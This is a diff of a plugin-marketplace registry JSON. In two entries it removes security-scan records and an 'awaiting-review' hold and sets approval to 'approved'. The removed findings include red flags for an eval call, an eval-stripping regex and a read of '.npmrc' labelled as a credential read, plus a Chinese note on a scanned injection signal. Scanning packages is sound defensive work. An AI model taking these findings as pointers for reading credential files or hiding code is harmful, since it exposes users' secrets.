-            "child-process:package/dist/utils/glab-executable.d.ts — L28: import { spawnSync } from 'node:child_process';",
-            "obfuscation:package/dist/hooks/knowledge-receipt-ledger.d.ts — L261: export declare function commitEmptyRetrieval(directory: string, input: Omit<CommitDisplayedMembershipInput, 'entries'>): Prom…",
-            "child-process:package/.opencode/skills/swarm-ci-monitor/scripts/observe-ci.ts — L1: import { execFileSync } from 'node:child_process';",
-            "child-process:package/dist/git/pr.d.ts — L1: import * as child_process from 'node:child_process';",
-            "child-process:package/dist/sandbox/win32/restricted-environment-executor.d.ts — L22: * Uses spawnSync to probe synchronously without throwing.",
-            "obfuscation:package/dist/tools/repo-graph/retrieval-router.d.ts — L53: export declare function classifyRetrieval(question: string): {",
-            "child-process:package/dist/hooks/review-receipt-scope.d.ts — L18: import * as child_process from 'node:child_process';",
-            "child-process:package/dist/hooks/reviewer-scope-lifecycle.d.ts — L1: import * as child_process from 'node:child_process';",
-            "child-process:package/dist/sandbox/win32/runner-client.d.ts — L12: import { spawn, spawnSync } from 'node:child_process';",
-            "child-process:package/dist/sandbox/macos/sandbox-exec-executor.d.ts — L4: * Wraps shell commands with sandbox-exec(8) to enforce file-write containment.",
-            "child-process:package/dist/tools/sast-baseline.d.ts — L193: * `exec(cmd)` line absorbs exactly one current `exec(cmd)` line; a second",
-            "child-process:package/dist/hooks/semantic-diff-injection.d.ts — L10: import * as child_process from 'node:child_process';",
-            "network-call:package/dist/hooks/shell-write-detect.d.ts — L214: * `builtin curl …`) bash errors \"not a shell builtin\" and runs nothing, so",
-            "child-process:package/dist/hooks/spawn-helper.d.ts — L1: import * as child_process from 'node:child_process';",
-            "child-process:package/dist/db/sqlite-loader.d.ts — L47: exec(sql: string): void;",
-            "child-process:package/dist/utils/transient-retry.d.ts — L22: * (e.g. spawnSync call sites).",
-            "child-process:package/dist/commands/_shared/url-security.d.ts — L1: import * as child_process from 'node:child_process';",
-            "network-call:package/dist/services/version-check.d.ts — L32: …nly dependency-injection seam. Production reads `_internals.fetch(...)`",
-            "child-process:package/dist/utils/windows-batch.d.ts — L6: * hardening `child_process.spawn` rejects a `.cmd`/`.bat` target with EINVAL",
-            "child-process:package/dist/background/workspace-snapshot.d.ts — L1: import * as child_process from 'node:child_process';",
-            "binary-blob:package/dist/lang/grammars/tree-sitter-bash.wasm",
-            "binary-blob:package/dist/lang/grammars/tree-sitter-c-sharp.wasm",
-            "binary-blob:package/dist/lang/grammars/tree-sitter-cpp.wasm",
-            "binary-blob:package/dist/lang/grammars/tree-sitter-css.wasm",
-            "binary-blob:package/dist/lang/grammars/tree-sitter-go.wasm",
-            "binary-blob:package/dist/lang/grammars/tree-sitter-ini.wasm",
-            "binary-blob:package/dist/lang/grammars/tree-sitter-java.wasm",
-            "binary-blob:package/dist/lang/grammars/tree-sitter-javascript.wasm",
-            "binary-blob:package/dist/lang/grammars/tree-sitter-kotlin.wasm",
-            "binary-blob:package/dist/lang/grammars/tree-sitter-python.wasm",
-            "binary-blob:package/dist/lang/grammars/tree-sitter-regex.wasm",
-            "binary-blob:package/dist/lang/grammars/tree-sitter-ruby.wasm",
-            "binary-blob:package/dist/lang/grammars/tree-sitter-rust.wasm",
-            "binary-blob:package/dist/lang/grammars/tree-sitter-swift.wasm",
-            "binary-blob:package/dist/lang/grammars/tree-sitter-tsx.wasm",
-            "binary-blob:package/dist/lang/grammars/tree-sitter-typescript.wasm"
-          ],
-          "redFlags": [
-            "obfuscation:package/dist/cli/index-7ryh498h.js — L2322: ASM_CONSTS[start] = eval(func);",
-            "obfuscation:package/dist/cli/index-eserz9as.js — L315: …eplace(/^(?:[A-Za-z_][A-Za-z0-9_]*=\\S+\\s+)+/, \"\").replace(/^eval(?:\\s+--)?\\s+[\"']?/, \"\").replace(/[\"']\\s*$/, \"\").replace(/^\\$\\(\\s*/, \"\").replace(…",
-            "credential-read:package/dist/cli/index-v7q3ab7a.js — L7573: \".npmrc\","
-          ],
-          "pluginModule": true,
-          "skillPayload": true
-        },
-        "verification": {
-          "status": "verified",
-          "level": "load",
-          "opencodeVersion": "2.5.1",
-          "verifiedAt": "2026-12-10T13:19:14.746Z",
-          "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/48554681073/job/149180920330",
-          "integrity": "sha512-lHL+E4ow4/Hvqg7ZR57Pjr6IycnUXD+sJYHJk6NGP5dzj+fBPZRcIS6kYUvuVlLAj76vbL2ZnCCbOuwMAxyAsw==",
-          "harnessGen": 6
-        },
-        "features": [
-          "server"
-        ],
-        "compat": {
-          "engines": "bun >=1.3.13; node >=22.13",
-          "peer": "@xenova/transformers@^2.17.2"
-        },
-        "contains": [
-          "plugin",
-          "skill"
-        ],
-        "integrity": "sha512-lHL+E4ow4/Hvqg7ZR57Pjr6IycnUXD+sJYHJk6NGP5dzj+fBPZRcIS6kYUvuVlLAj76vbL2ZnCCbOuwMAxyAsw==",
-        "publishedAt": "2026-12-10T11:57:54.795Z",
-        "reason": "awaiting-review",
-        "heldAt": "2026-12-10T12:48:56.463Z"
-      }
+      "approval": "approved"
     },
     {
       "name": "opencode-system-monitor",
@@ -421244,8 +420842,7 @@
       "compat": {
         "peer": "@opencode-ai/plugin@>=1.0.0"
       },
-      "approval": "pending",
-      "approvalReason": "L0.5 命中注入信号（score 0.736 ≥ 0.662，块 content:assets/commands/thrum-reply.md）；LLM 判 pass：三个扫描命中均为本地 CLI 调用（execFile 使用 argv 数组无 shell 字符串，分别调用本地 thrum 与 bash 运行本地脚本），未显示任何网络调用、凭据处理或注入点，且 manifests 描述与多 agent 协调功能一致。"
+      "approval": "approved"
     },
     {
       "name": "oh-my-opencode-slim-f",
